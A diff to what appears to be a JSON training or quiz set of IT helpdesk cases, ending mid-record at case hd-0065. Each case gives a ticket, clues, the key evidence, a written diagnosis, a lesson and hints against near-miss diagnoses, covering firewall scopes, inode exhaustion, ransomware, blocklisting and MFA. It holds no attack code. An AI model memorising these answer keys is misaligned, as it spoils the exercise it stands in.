@@ -858,6 +858,162 @@
     "routing",
     "internal sites"
    ]
+  },
+  "hdb_pagefile": {
+   "name": "Page file too small or disabled",
+   "cat": "end",
+   "aka": [
+    "memory",
+    "virtual memory",
+    "pagefile",
+    "page file",
+    "out of memory",
+    "ram"
+   ]
+  },
+  "hdb_gpo_logon": {
+   "name": "Slow Group Policy / logon scripts",
+   "cat": "id",
+   "aka": [
+    "slow",
+    "login",
+    "logon",
+    "boot",
+    "startup",
+    "group policy",
+    "gpo",
+    "welcome screen"
+   ]
+  },
+  "hdb_mfa_fatigue": {
+   "name": "MFA push fatigue attack",
+   "cat": "sec",
+   "aka": [
+    "mfa",
+    "2fa",
+    "multi factor",
+    "push",
+    "authenticator",
+    "approve",
+    "notifications"
+   ]
+  },
+  "hdb_browser_ext": {
+   "name": "Browser extension interfering",
+   "cat": "end",
+   "aka": [
+    "browser",
+    "extension",
+    "plugin",
+    "add-on",
+    "chrome",
+    "edge"
+   ]
+  },
+  "hdc_dock": {
+   "name": "Docking station fault",
+   "cat": "end",
+   "aka": [
+    "dock",
+    "docking station",
+    "usb-c",
+    "monitor",
+    "display",
+    "no signal"
+   ]
+  },
+  "hdc_av_scan": {
+   "name": "Antivirus full scan hogging resources",
+   "cat": "end",
+   "aka": [
+    "antivirus",
+    "defender",
+    "full scan",
+    "cpu",
+    "slow",
+    "fan"
+   ]
+  },
+  "hdc_runaway_process": {
+   "name": "Runaway process stuck in a loop",
+   "cat": "srv",
+   "aka": [
+    "cpu",
+    "high load",
+    "load average",
+    "100%",
+    "hung process",
+    "slow"
+   ]
+  },
+  "hdc_cert_chain": {
+   "name": "Missing intermediate certificate",
+   "cat": "srv",
+   "aka": [
+    "certificate",
+    "chain",
+    "intermediate",
+    "ssl",
+    "tls",
+    "https",
+    "untrusted"
+   ]
+  },
+  "hdc_inbox_rule": {
+   "name": "User inbox rule moving or deleting mail",
+   "cat": "mail",
+   "aka": [
+    "inbox rule",
+    "outlook rule",
+    "rules",
+    "missing email",
+    "forwarding",
+    "deleted items"
+   ]
+  },
+  "hdd_update_stuck": {
+   "name": "Windows Update failing to install",
+   "cat": "end",
+   "aka": [
+    "windows update",
+    "update failed",
+    "updates",
+    "stuck updating",
+    "0x800f"
+   ]
+  },
+  "hdd_fast_startup": {
+   "name": "Fast Startup preventing a full restart",
+   "cat": "end",
+   "aka": [
+    "fast startup",
+    "hibernation",
+    "restart",
+    "reboot",
+    "uptime"
+   ]
+  },
+  "hdd_wrong_otp_entry": {
+   "name": "Code taken from the wrong authenticator entry",
+   "cat": "id",
+   "aka": [
+    "authenticator",
+    "code",
+    "wrong account",
+    "otp",
+    "mfa"
+   ]
+  },
+  "hdd_sms_delay": {
+   "name": "SMS sign-in codes delayed or not arriving",
+   "cat": "id",
+   "aka": [
+    "sms",
+    "text message",
+    "code",
+    "verification code",
+    "mfa"
+   ]
   }
  },
  "cases": [
@@ -1747,6 +1903,2839 @@
     "runaway_log": "No single huge file here. Count the files, not the bytes."
    },
    "lesson": "'No space left on device' with free space in df -h: check df -i. Millions of tiny files can exhaust inodes long before the disk is full."
+  },
+  {
+   "id": "hd-0047",
+   "dx": "startup_apps",
+   "subj": "New laptop takes ages to be usable after I sign in",
+   "body": "I get to the desktop quickly but then everything is frozen for about five minutes. Icons keep popping up in the corner. My old laptop at my last job was way faster.",
+   "c": {
+    "remote": "Task Manager > Startup apps: 17 enabled. 'High' impact: Spotify, Dropbox, Steam, Adobe Creative Cloud, Zoom, a 'PC Cleaner' trial, vendor 'Support Assistant', Skype.",
+    "logs": "Diagnostics-Performance 100: Windows has started up: Boot Duration 211843ms. Several 101 events: 'This application took longer than usual to start up...' for Dropbox.exe, Steam.exe, Creative Cloud.exe.",
+    "res": "NVMe SSD, 62% free, 16 GB RAM. 10 minutes after sign-in: CPU 4%, disk 1%.",
+    "change": "\"I installed my usual apps on day one, and some other bits that came with the vendor tools.\"",
+    "ping": "Logon server reachable, 2 ms."
+   },
+   "key": [
+    "remote",
+    "logs"
+   ],
+   "why": "Seventeen auto-start apps (several of them heavy) all launch at sign-in and fight for disk and CPU. Once they settle the machine is fine. Disable the ones the user doesn't need at startup and remove the trial junk.",
+   "lesson": "'Slow for a few minutes after sign-in, then fine' is startup load. Check Task Manager's Startup tab and Diagnostics-Performance events 100/101 before blaming hardware.",
+   "topics": [
+    "Windows",
+    "Performance"
+   ],
+   "near": {
+    "hdb_gpo_logon": "Group Policy finishes before the desktop appears. The freeze happens after, while the tray apps load."
+   },
+   "from": "Jasmine, Marketing (new starter)"
+  },
+  {
+   "id": "hd-0048",
+   "dx": "firewall_rule",
+   "subj": "Reporting app can't find the new database",
+   "body": "We moved the reporting DB to the new server SQL03 yesterday. On SQL03 itself, Management Studio connects fine. From the app server we get 'server was not found or was not accessible'.",
+   "c": {
+    "error": "\"A network-related or instance-specific error occurred while establishing a connection to SQL Server. The server was not found or was not accessible... (provider: TCP Provider, error: 0)\"",
+    "remote": "From APP02: Test-NetConnection sql03 -Port 1433\nComputerName     : sql03\nRemoteAddress    : 10.20.1.15\nRemotePort       : 1433\nTcpTestSucceeded : False\n(PingSucceeded True)",
+    "logs": "SQL03 pfirewall.log:\n2026-12-03 09:14:22 DROP TCP 10.20.3.21 10.20.1.15 51544 1433 52 S 3125 0 64240 - - - RECEIVE",
+    "svc": "SQL03: MSSQLSERVER running, TCP/IP enabled, listening on 0.0.0.0:1433 (netstat).",
+    "dns": "sql03.corp.example -> 10.20.1.15. Correct."
+   },
+   "key": [
+    "remote",
+    "logs"
+   ],
+   "why": "SQL Server is listening, but the Windows Defender Firewall on the new server has no inbound rule for TCP 1433, so connections from other machines are dropped. Local connections don't cross the host firewall. Add a rule scoped to the app servers.",
+   "lesson": "'Works locally, fails remotely' plus a listening service = something in the path is blocking. Test-NetConnection -Port and the firewall log (DROP) prove it quickly.",
+   "topics": [
+    "Windows Server",
+    "SQL Server",
+    "Networking"
+   ],
+   "near": {
+    "service_crashed": "The service is running and listening. Something between the client and the port is dropping the SYNs."
+   },
+   "from": "Daniel, BI Developer"
+  },
+  {
+   "id": "hd-0049",
+   "dx": "outlook_addin",
+   "subj": "Outlook closes itself when I click on certain emails",
+   "body": "Since Wednesday Outlook just disappears when I open some messages, mostly ones with PDFs. No error. It restarts and says it closed unexpectedly.",
+   "c": {
+    "logs": "Application Error 1000: Faulting application name: OUTLOOK.EXE, version 16.0.x, Faulting module name: ExampleSignConnect.dll, Exception code: 0xc0000005.",
+    "remote": "Started with 'outlook.exe /safe': opened the same PDF emails 10 times, no crash. File > Options > Add-ins lists 'ExampleSign for Outlook' (COM add-in, active).",
+    "chg": "CHG-4398 (Wed): ExampleSign e-signature add-in pushed to the Legal department.",
+    "res": "OST file 6.2 GB, mailbox 41 GB of 100 GB. RAM 47%.",
+    "others": "\"Tom in Legal said his did it too.\""
+   },
+   "key": [
+    "logs",
+    "remote"
+   ],
+   "why": "The new e-signature COM add-in crashes when it inspects PDF attachments, and it takes Outlook down with it. Safe mode (no add-ins) is stable and the crash names the add-in's DLL. Disable it and send the crash to the vendor.",
+   "lesson": "If Outlook crashes normally but works in /safe mode, suspect an add-in. Event 1000's 'Faulting module name' usually tells you which one.",
+   "topics": [
+    "Outlook",
+    "Microsoft 365"
+   ],
+   "near": {
+    "ost_corrupt": "The cache is normal size and safe mode uses the same OST without crashing. What does safe mode turn off?"
+   },
+   "from": "Lena, Legal"
+  },
+  {
+   "id": "hd-0050",
+   "dx": "firewall_rule",
+   "subj": "Our team can't remote onto anything since the move",
+   "body": "We moved desks to the 3rd floor on Monday. Since then none of us can RDP to the servers or user PCs. People on other teams can, and we can still browse and email.",
+   "c": {
+    "ipcfg": "Helpdesk PCs now 10.0.60.0/24 (VLAN 60, floor 3). Previously 10.0.50.0/24.",
+    "logs": "Target PC pfirewall.log: DROP TCP 10.0.60.23 10.0.12.88 50211 3389 ... RECEIVE\nGPO 'Workstation Firewall': inbound rule 'Remote Desktop (TCP-In)' remote address scope = 10.0.50.0/24.",
+    "remote": "Test-NetConnection pc-0488 -Port 3389 from a helpdesk PC: TcpTestSucceeded : False. Same test from an IT ops PC on 10.0.50.x: True.",
+    "chg": "CHG-4402: Service desk relocated to floor 3, new VLAN 60. No firewall/GPO changes listed.",
+    "ad": "Helpdesk accounts in 'RDP-Admins' group as before."
+   },
+   "key": [
+    "logs",
+    "remote"
+   ],
+   "why": "The GPO firewall rule only allows RDP from the old helpdesk subnet. After the move to VLAN 60 their source addresses fall outside the rule's scope, so every target drops the connection. Update the scope (better: use a named admin subnet group).",
+   "lesson": "When only connections from one place fail after a move, check source-address scopes in firewall rules. Network moves need firewall review, not just a VLAN change.",
+   "topics": [
+    "Windows Firewall",
+    "Group Policy"
+   ],
+   "near": {
+    "wrong_vlan": "The VLAN is correct and intended. Something on the targets still expects the old addresses."
+   },
+   "from": "Service Desk (team lead)"
+  },
+  {
+   "id": "hd-0051",
+   "dx": "inode",
+   "subj": "Customers can't stay logged in to the portal",
+   "body": "Customers say they log in and get bounced straight back to the login page. Started this morning. The web server's dashboard says the disk is less than half full.",
+   "c": {
+    "logs": "PHP Warning: session_start(): open(/var/lib/php/sessions/sess_4b1f..., O_RDWR) failed: No space left on device (28)",
+    "res": "web02 $ df -h /\nFilesystem  Size  Used Avail Use% Mounted on\n/dev/sda2    50G   21G   27G  44% /\nweb02 $ df -i /\nFilesystem  Inodes   IUsed IFree IUse% Mounted on\n/dev/sda2  3276800 3276800    0  100% /",
+    "remote": "find /var/lib/php/sessions -type f | wc -l -> 3,212,440. Oldest from 7 weeks ago. The session clean-up cron job was removed in a config tidy-up.",
+    "svc": "nginx and php-fpm running, returning HTTP 200."
+   },
+   "key": [
+    "logs",
+    "res"
+   ],
+   "why": "Millions of old session files used up every inode, so PHP can't create new session files even though there are 27 GB free. Logins don't stick without a session. Delete old sessions and restore the clean-up job.",
+   "lesson": "'No space left on device' with free space in df -h: run df -i. Many tiny files (sessions, cache, mail queue) run out of inodes before they run out of bytes.",
+   "topics": [
+    "Linux",
+    "Web servers",
+    "Storage"
+   ],
+   "near": {
+    "disk_full": "df -h says 27 GB free. Check the other thing a filesystem can run out of."
+   },
+   "from": "Ruth, Customer Portal team"
+  },
+  {
+   "id": "hd-0052",
+   "dx": "ransomware",
+   "subj": "Last night's incremental backup was 40x bigger than normal",
+   "body": "Nightly incremental for FILES01 is usually around 40 GB. Last night it tried to copy 1.9 TB and failed on space. Looks like nearly every file on the Projects share changed?",
+   "c": {
+    "logs": "FILES01 Security 4663 (object access, write) from CORP\\akhan, client LT-0451: ~310,000 events between 01:12 and 03:40.",
+    "remote": "\\\\files01\\projects: files renamed to *.docx.qwx, *.xlsx.qwx. Each folder now has RESTORE_FILES.txt. Opening a .qwx shows random bytes.",
+    "res": "FILES01 disk 71% used, healthy. RAID OK.",
+    "ad": "akhan: last logon LT-0451 at 01:09 (user on leave this week).",
+    "chg": "No changes scheduled for FILES01 or the Projects share."
+   },
+   "key": [
+    "logs",
+    "remote"
+   ],
+   "why": "Ransomware running under akhan's account on LT-0451 rewrote every file it could reach on the share overnight. That is why the backup saw 'changes' everywhere. Isolate LT-0451, disable the account, and restore from a backup taken before 01:12.",
+   "lesson": "A sudden huge change rate in backups, mass renames and a note in every folder means ransomware. Isolate the source machine first. Backups only help if they are older than the infection and protected from it.",
+   "topics": [
+    "Security",
+    "Incident response",
+    "Backup"
+   ],
+   "near": {
+    "raid_degraded": "The storage is healthy. The files themselves have been rewritten. By whom?"
+   },
+   "from": "Ola, Backup Admin"
+  },
+  {
+   "id": "hd-0053",
+   "dx": "faulty_ram",
+   "subj": "PC keeps blue screening, different error each time",
+   "body": "My workstation has blue screened 5 times since Thursday. Each time it shows a different stop code. In between, SolidWorks sometimes just vanishes.",
+   "c": {
+    "logs": {
+     "table": {
+      "columns": [
+       "Time",
+       "Source",
+       "ID",
+       "Message"
+      ],
+      "rows": [
+       [
+        "Thu 10:42",
+        "BugCheck",
+        "1001",
+        "The bugcheck was: 0x0000001a (MEMORY_MANAGEMENT)"
+       ],
+       [
+        "Thu 15:07",
+        "BugCheck",
+        "1001",
+        "The bugcheck was: 0x00000050 (PAGE_FAULT_IN_NONPAGED_AREA)"
+       ],
+       [
+        "Fri 09:13",
+        "BugCheck",
+        "1001",
+        "The bugcheck was: 0x0000004e (PFN_LIST_CORRUPT)"
+       ],
+       [
+        "Fri 14:55",
+        "Application Error",
+        "1000",
+        "Faulting application name: SLDWORKS.exe, exception code 0xc0000005"
+       ],
+       [
+        "Mon 11:20",
+        "BugCheck",
+        "1001",
+        "The bugcheck was: 0x0000003b (SYSTEM_SERVICE_EXCEPTION)"
+       ]
+      ]
+     },
+     "note": "Several different stop codes, no single driver named."
+    },
+    "change": "\"Desktop support fitted an extra 16 GB stick on Wednesday so the big assemblies open faster.\"",
+    "remote": "Windows Memory Diagnostic (extended) after reboot: \"The Windows Memory Diagnostic tested the computer's memory and detected hardware errors.\"",
+    "chg": "Graphics driver 551.x deployed to all CAD workstations 3 weeks ago. 40 other workstations have it with no crashes."
+   },
+   "key": [
+    "logs",
+    "remote",
+    "change"
+   ],
+   "why": "A newly fitted RAM module is bad (or mismatched). Random, varying stop codes and random app crashes started right after it went in, and the memory test confirms hardware errors. Remove or replace the new stick and retest.",
+   "lesson": "Many different stop codes with no common driver point at hardware, usually RAM. Ask what hardware changed and run a memory test. A driver bug tends to crash the same way every time.",
+   "topics": [
+    "Windows",
+    "Hardware",
+    "BSOD"
+   ],
+   "near": {
+    "driver": "A bad driver usually gives the same stop code and names a module. These codes vary. What hardware changed?"
+   },
+   "from": "Owen, Engineering"
+  },
+  {
+   "id": "hd-0054",
+   "dx": "blocklisted",
+   "subj": "Half our emails to customers come straight back",
+   "body": "Since this morning, lots of replies to customers bounce within seconds. Internal emails are fine. Some customers get them, some don't.",
+   "c": {
+    "error": "NDR: 554 5.7.1 Service unavailable; Client host [203.0.113.10] blocked using zen.spamhaus.org",
+    "logs": "Edge firewall, last 24h: 10.30.4.77 (WH-PC07, warehouse) opened 48,211 outbound TCP/25 connections straight to the internet. Normal clients: 0.",
+    "dns": "MX lookups fine. SPF for example.com includes 203.0.113.10: pass.",
+    "svc": "Mail server MAIL01 healthy. Outbound queue small; failures are 5xx rejections from receiving servers.",
+    "others": "\"The other office uses the same mail server and has the same problem.\""
+   },
+   "key": [
+    "error",
+    "logs"
+   ],
+   "why": "An infected warehouse PC is sending spam on port 25 through the same public NAT address the mail server uses, so the address got listed on a DNS blocklist. Receivers that check that list reject all mail from it. Isolate the PC, block outbound 25 for everything except the mail server, then request delisting.",
+   "lesson": "A '5.7.1 ... blocked using <list>' bounce means the sending IP is on a blocklist. Find what else sends through that public IP, and only let the mail server talk SMTP outbound.",
+   "topics": [
+    "Email",
+    "Security"
+   ],
+   "near": {
+    "spf_fail": "SPF passes. The rejection names a list and your IP, not your domain's authentication."
+   },
+   "from": "Ben, Customer Service"
+  },
+  {
+   "id": "hd-0055",
+   "dx": "disk_full",
+   "subj": "Laptop flagged as out of compliance again",
+   "body": "I keep getting emails saying my laptop is missing patches. It tries every night and fails. Now Excel won't save the budget workbook either. I restarted yesterday like you asked.",
+   "c": {
+    "error": "Windows Update: \"There were some problems installing updates... (0x80070070)\". Excel: \"Disk is full.\"",
+    "res": "C: 476 GB, 1.1 GB free. Largest folder: C:\\Users\\priya\\OneDrive - Example Corp (418 GB), every folder set to 'Always keep on this device'. CPU 9%, RAM 58%.",
+    "logs": "srv 2013: The C: disk is at or near capacity. You may need to delete some files.",
+    "change": "\"I clicked 'Always keep on this device' on the whole OneDrive so I could work on the plane last month.\"",
+    "when": "\"Restarted yesterday afternoon, still the same.\""
+   },
+   "key": [
+    "res",
+    "error"
+   ],
+   "why": "Pinning the entire OneDrive library made every synced file download locally and filled C:. Windows Update error 0x80070070 is ERROR_DISK_FULL. Set the folders back to 'Free up space' (Files On-Demand) and the updates install.",
+   "lesson": "Update error 0x80070070 means 'not enough disk space'. With OneDrive Files On-Demand, 'Always keep on this device' turns cloud placeholders into real local files.",
+   "topics": [
+    "Windows",
+    "OneDrive",
+    "Windows Update"
+   ],
+   "near": {
+    "pending_reboot": "They already rebooted and it still fails. Look at what the update error code means."
+   },
+   "from": "Priya, Finance"
+  },
+  {
+   "id": "hd-0056",
+   "dx": "spooler",
+   "subj": "All my printers keep vanishing from the list",
+   "body": "Two or three times a day, Word says there are no printers installed. If I reboot they come back for a while. Other people in the office can print.",
+   "c": {
+    "svc": "Print Spooler: Stopped (Startup type Automatic). Recovery options: take no action after the 2nd failure.",
+    "logs": "Service Control Manager 7031: The Print Spooler service terminated unexpectedly. It has done this 4 time(s).",
+    "remote": "C:\\Windows\\System32\\spool\\PRINTERS contains FP00031.SPL (214 MB) and FP00031.SHD from yesterday 16:02. Spooler crashes about 30 s after starting each time it tries to process it.",
+    "chg": "No printer drivers changed. Same driver version as the rest of the office.",
+    "others": "\"Only me.\""
+   },
+   "key": [
+    "svc",
+    "logs",
+    "remote"
+   ],
+   "why": "A corrupt job stuck in the local spool folder crashes the spooler every time it starts. With the spooler stopped, apps see no printers. Stop the spooler, delete the stuck .SPL/.SHD files, and start it again.",
+   "lesson": "'No printers installed' means the Print Spooler service isn't running. If it keeps dying, look in spool\\PRINTERS for stuck jobs before reinstalling drivers.",
+   "topics": [
+    "Printing",
+    "Windows services"
+   ],
+   "near": {
+    "printer_driver": "Same driver as everyone else who can print. Why does the service itself keep stopping?"
+   },
+   "from": "Mike, Logistics"
+  },
+  {
+   "id": "hd-0057",
+   "dx": "memory_leak",
+   "subj": "ALERT: RDSH02 available memory below 5%",
+   "body": "Recurring alert, third day running. Users on RDSH02 complain everything is sluggish after lunch. A reboot overnight 'fixes' it until the next afternoon.",
+   "c": {
+    "res": "RAM 31.6 of 32 GB used. Top process by private bytes: PrintTrackAgent.exe (SYSTEM) 18.9 GB. Highest user process: OUTLOOK.EXE 610 MB. CPU 35%.",
+    "logs": "Resource-Exhaustion-Detector 2004: Windows successfully diagnosed a low virtual memory condition. The following programs consumed the most virtual memory: PrintTrackAgent.exe (4120) consumed 20291731456 bytes, ...",
+    "chg": "CHG-4410 (Mon): Print tracking agent upgraded 4.1 -> 4.2 on all session hosts.",
+    "remote": "Perfmon: PrintTrackAgent.exe Private Bytes rises in a straight line, about 2.5 GB per hour, from 300 MB after boot. Never drops.",
+    "others": "\"RDSH01 has the same agent and also gets slow by late afternoon, it just has more RAM.\""
+   },
+   "key": [
+    "res",
+    "remote"
+   ],
+   "why": "Agent version 4.2 leaks memory: its private bytes rise in a straight line and are never freed until the service restarts. Roll back or get a vendor fix. Meanwhile, restart the service on a schedule.",
+   "lesson": "Memory that climbs steadily and only resets on restart is a leak. Graph one process's Private Bytes over time to see it. Then check what was updated just before it started.",
+   "topics": [
+    "Windows Server",
+    "RDS",
+    "Performance"
+   ],
+   "near": {
+    "hdb_pagefile": "There's plenty of physical RAM; one process is eating it. Watch which one grows."
+   },
+   "from": "Monitoring (RDS farm)"
+  },
+  {
+   "id": "hd-0058",
+   "dx": "dc_unreachable",
+   "subj": "New starter at the branch can't sign in to her PC",
+   "body": "Nadia started today. Her laptop says there are currently no servers available to service the request. Everyone else in the branch got in, but their H: drives have red crosses.",
+   "c": {
+    "error": "\"There are currently no logon servers available to service the logon request.\"",
+    "ping": "Branch gateway 10.42.0.1: replies. HQ domain controllers 10.10.0.10 and 10.10.0.11: Request timed out. 8.8.8.8: replies (via LTE backup).",
+    "svc": "WAN monitor: Harbour Street MPLS circuit DOWN since 07:38. Branch failed over to LTE backup, which only carries internet traffic.",
+    "ad": "Account n.ahmed created yesterday, enabled, never logged on. Password set by HR onboarding.",
+    "others": "\"Everyone who's used their laptop here before can sign in, just no drives.\""
+   },
+   "key": [
+    "ping",
+    "svc",
+    "error"
+   ],
+   "why": "The branch has no route to any domain controller while the WAN circuit is down. Existing users sign in with cached credentials. A brand-new account has nothing cached, so it needs a DC and fails.",
+   "lesson": "'No logon servers available' means the client can't reach any DC. Users who have signed in before can still use cached credentials, which hides the outage until someone new tries.",
+   "topics": [
+    "Active Directory",
+    "WAN"
+   ],
+   "near": {
+    "pw_expired": "Her account is fine. The error says the PC can't reach a server to check it at all."
+   },
+   "from": "Harbour Street branch office"
+  },
+  {
+   "id": "hd-0059",
+   "dx": "disk_full",
+   "subj": "Builds die halfway through with copy errors",
+   "body": "Visual Studio solution builds randomly fail on file copy steps. Nothing changed in the repo, and the build server builds the same commit fine.",
+   "c": {
+    "error": "error MSB3021: Unable to copy file \"obj\\Release\\Api.dll\" to \"bin\\Release\\Api.dll\". There is not enough space on the disk.",
+    "res": "C: 0.4 GB free of 512 GB. Largest single file: C:\\Users\\marek\\AppData\\Local\\Packages\\CanonicalGroupLimited.Ubuntu22.04LTS_...\\LocalState\\ext4.vhdx = 291 GB. CPU 85% during build.",
+    "remote": "Inside WSL, df -h / shows 38 GB used. The ext4.vhdx file on Windows stays at 291 GB: the virtual disk grew when old Docker images were pulled and never shrank after they were deleted.",
+    "others": "\"The CI build server is fine with the same commit.\""
+   },
+   "key": [
+    "error",
+    "res"
+   ],
+   "why": "The WSL2 virtual disk grew to 291 GB and does not shrink on its own when files inside it are deleted, so the host C: drive ran out of space. The build fails when MSBuild copies outputs. Compact the VHDX (or move WSL to another disk).",
+   "lesson": "WSL2 and Docker Desktop virtual disks grow automatically but don't shrink by themselves: check the size of the .vhdx file on the host, not only free space inside the VM. High CPU during a build is normal.",
+   "topics": [
+    "Windows",
+    "WSL",
+    "Developer tools"
+   ],
+   "near": {
+    "memory_leak": "CPU is busy during a build, that's normal. Read the exact build error."
+   },
+   "from": "Marek, Developer"
+  },
+  {
+   "id": "hd-0060",
+   "dx": "printer_driver",
+   "subj": "Can't choose the letterhead tray any more",
+   "body": "Since I got my new laptop I can't pick tray 3 (letterhead) or stapling when printing on the big copier. It just prints on plain paper from tray 1.",
+   "c": {
+    "remote": "Printer properties for 'MFP-Ground': driver = 'Microsoft IPP Class Driver'. Device settings show only Tray 1 / Auto, no finisher.",
+    "others": "\"Sam's old laptop still shows all the trays.\" Sam's queue uses 'Example MFP C450 PCL6' driver from the print server.",
+    "change": "\"New laptop on Monday. I added the copier myself from 'Add a printer', it found it straight away.\"",
+    "ping": "MFP-Ground 10.5.1.30 replies, web page shows no errors, tray 3 loaded.",
+    "svc": "Print server PRT01 and its queues healthy."
+   },
+   "key": [
+    "remote",
+    "others"
+   ],
+   "why": "Adding the copier directly from Windows installed the generic IPP class driver, which doesn't know about the extra trays or the finisher. Connect to the print server queue (or install the model's driver) so the right options appear.",
+   "lesson": "Missing trays, duplex or finishing options usually mean a generic or wrong driver. Compare the driver name with a PC that works.",
+   "topics": [
+    "Printing",
+    "Windows"
+   ],
+   "near": {
+    "printer_ip": "The printer is reachable and printing. The problem is which options the PC thinks it has."
+   },
+   "from": "Hannah, Reception"
+  },
+  {
+   "id": "hd-0061",
+   "dx": "stale_creds",
+   "subj": "Locked out AGAIN, third morning in a row",
+   "body": "Every morning around 8 my account is locked. Helpdesk unlocks it, then the next morning it's locked again. I'm typing the right password, I promise.",
+   "c": {
+    "ad": "Locked out. Password last set Monday (expired, changed at logon). badPwdCount climbs while she is not at her desk.",
+    "logs": {
+     "table": {
+      "columns": [
+       "Time",
+       "DC",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "07:52",
+        "DC01",
+        "4740",
+        "A user account was locked out. Account: rmills. Caller Computer Name: MAIL01"
+       ],
+       [
+        "Prev. day 07:49",
+        "DC02",
+        "4740",
+        "A user account was locked out. Account: rmills. Caller Computer Name: MAIL01"
+       ],
+       [
+        "07:51",
+        "MAIL01 IIS",
+        "401",
+        "POST /Microsoft-Server-ActiveSync ... User=rmills DeviceType=iPad, repeated every few minutes"
+       ]
+      ]
+     },
+     "note": "Lockouts all come from the mail server's ActiveSync endpoint."
+    },
+    "change": "\"I changed my password Monday because it expired.\"",
+    "remote": "Asked about devices: \"Oh, there's the old work iPad in the kitchen at my place, it still does my email I think.\""
+   },
+   "key": [
+    "logs",
+    "remote"
+   ],
+   "why": "An old iPad still has the previous password saved in its mail app and retries via ActiveSync, which locks the account each morning. Update or remove the account on the iPad. Unlocking alone will keep failing.",
+   "lesson": "Repeated lockouts after a password change: find the source in event 4740 (Caller Computer Name). A server name like the mail server points at a phone or tablet with old saved credentials.",
+   "topics": [
+    "Active Directory",
+    "Exchange",
+    "Account lockout"
+   ],
+   "near": {
+    "locked_out": "Yes, it's locked, but that's the symptom. What keeps locking it?"
+   },
+   "from": "Rachel, Payroll"
+  },
+  {
+   "id": "hd-0062",
+   "dx": "subnet_overlap",
+   "subj": "Only the finance server fails when I work on the train",
+   "body": "On the train I use my phone as a hotspot and connect the VPN. Email, Teams, intranet all work. But the finance system won't open and the F: drive is unavailable. In the office it's fine.",
+   "c": {
+    "ipcfg": "Wi-Fi: 172.20.10.4/28, gateway 172.20.10.1 (iPhone hotspot). VPN adapter: 10.250.8.22, gets route 172.20.0.0/16 via the tunnel.",
+    "ping": "ping 172.20.10.12 (FIN01): \"Reply from 172.20.10.4: Destination host unreachable.\" ping 172.20.4.20 (intranet): replies in 38 ms.",
+    "remote": "route print: 172.20.10.0 255.255.255.240 On-link 172.20.10.4 (Wi-Fi). 172.20.0.0 255.255.0.0 via VPN. The /28 is more specific, so it wins.",
+    "dns": "fin01.corp.example -> 172.20.10.12. Correct.",
+    "ad": "Member of Finance-FileShare and FIN-App-Users. Account fine."
+   },
+   "key": [
+    "ipcfg",
+    "remote"
+   ],
+   "why": "The phone hotspot hands out 172.20.10.0/28, which is inside the company's 172.20.0.0/16. Windows sends traffic for FIN01 (172.20.10.12) to the local hotspot network instead of the VPN, because the more specific route wins. Other servers outside that /28 work.",
+   "lesson": "If only some internal addresses fail over VPN, compare them with the local network's subnet. The most specific route wins, and a local network inside your corporate range will steal that traffic.",
+   "topics": [
+    "VPN",
+    "Routing",
+    "IP addressing"
+   ],
+   "near": {
+    "split_tunnel": "The tunnel does carry 172.20.0.0/16. A more specific local route is taking part of it away."
+   },
+   "from": "Laura, Finance Controller"
+  },
+  {
+   "id": "hd-0063",
+   "dx": "spf_fail",
+   "subj": "Staff say payslip emails ended up in junk",
+   "body": "This month nearly everyone found their payslip email in junk, or not at all. Some people with personal addresses say it never arrived. It's the same email as always.",
+   "c": {
+    "error": "Message header from a staff mailbox:\nAuthentication-Results: spf=fail (sender IP is 198.51.100.40) smtp.mailfrom=example.com; dkim=none (message not signed) header.d=none;dmarc=fail action=quarantine header.from=example.com;compauth=fail reason=000",
+    "dns": "TXT example.com: \"v=spf1 include:spf.protection.outlook.com ip4:203.0.113.10 -all\"\nTXT _dmarc.example.com: \"v=DMARC1; p=quarantine; rua=mailto:dmarc@example.com\"",
+    "chg": "CHG-4371: Payroll moved to new bureau 'PayPoint'. They send payslips as payroll@example.com from their platform.",
+    "res": "Payroll shared mailbox 8 GB of 50 GB.",
+    "others": "\"Even the payroll team got theirs in junk.\""
+   },
+   "key": [
+    "error",
+    "dns",
+    "chg"
+   ],
+   "why": "The new payroll bureau sends as example.com from 198.51.100.40, which isn't in the SPF record. SPF fails, DKIM isn't set up, so DMARC fails and the policy says quarantine. Add the bureau to SPF (or have them DKIM-sign as example.com).",
+   "lesson": "When a third party sends mail as your domain, it must pass SPF or DKIM with alignment, or DMARC will junk or reject it. Check Authentication-Results before blaming the content.",
+   "topics": [
+    "Email",
+    "DNS",
+    "SPF/DMARC"
+   ],
+   "near": {
+    "spam_content": "The content is the same as every month. Look at the authentication results in the header."
+   },
+   "from": "Kirsty, HR"
+  },
+  {
+   "id": "hd-0064",
+   "dx": "mfa_old_phone",
+   "subj": "Never get the text code anymore",
+   "body": "Since last week, when I sign in to the portal from a customer site it says it sent me a code by text, but nothing arrives. I've waited ages. My mobile works fine for calls.",
+   "c": {
+    "ad": "Entra ID > Authentication methods: Phone (SMS) +44 7700 900417, registered 2021. No Authenticator app registered.",
+    "change": "\"Moved to a new network and a new number last Monday. The company has my new number, I told HR.\"",
+    "logs": "Entra sign-in log: Failure 500121 'Authentication failed during strong authentication request.' Additional details: SMS sent to +44 XXXXXXXX17, user did not complete.",
+    "remote": "His phone's number is +44 7700 900982. HR system updated, but HR data doesn't touch registered authentication methods.",
+    "clock": "Phone time automatic and correct."
+   },
+   "key": [
+    "ad",
+    "remote"
+   ],
+   "why": "The SMS second factor is still registered to his old number, so the codes go to a SIM he no longer has. Updating HR records doesn't change authentication methods. Verify his identity, then update the method (ideally move him to Authenticator).",
+   "lesson": "An MFA method is its own registration, separate from the HR profile. A new number or phone means re-registering, after you have verified who the person is.",
+   "topics": [
+    "Entra ID",
+    "MFA"
+   ],
+   "near": {
+    "totp_clock": "Phone time is fine, and SMS codes don't depend on the clock. Where is the code being sent?"
+   },
+   "from": "Gareth, Field Engineer"
+  },
+  {
+   "id": "hd-0065",
+   "dx": "ssh_hostkey",
+   "subj": "Patch playbook red for db04 only",
+   "body": "Nightly Ansible run shows db04 as UNREACHABLE since Thursday. All other servers green. I can ping db04 and the database is up.",
+   "c": {
+    "error": "fatal: [db04]: UNREACHABLE! => {\"changed\": false, \"msg\": \"Failed to connect to the host via ssh: ... Host key verification failed.\", \"unreachable\": true}",
+    "chg": "CHG-4391 (Thu): db04 boot disk replaced and OS reinstalled from the standard image, data volume reattached. Same name and IP.",
+    "remote": "ssh -v ansible@db04 from the control node: 'Connection established', server banner OpenSSH_9.6 received, then 'WARNING: REMOTE HOST IDENTIFICATION HAS CHANGED! ... Offending ED25519 key in /home/ansible/.ssh/known_hosts:41'.",
+    "ping": "db04 10.60.2.14: replies, 0% loss.",
+    "svc": "PostgreSQL on db04 healthy, replicas in sync."
+   },
+   "key": [
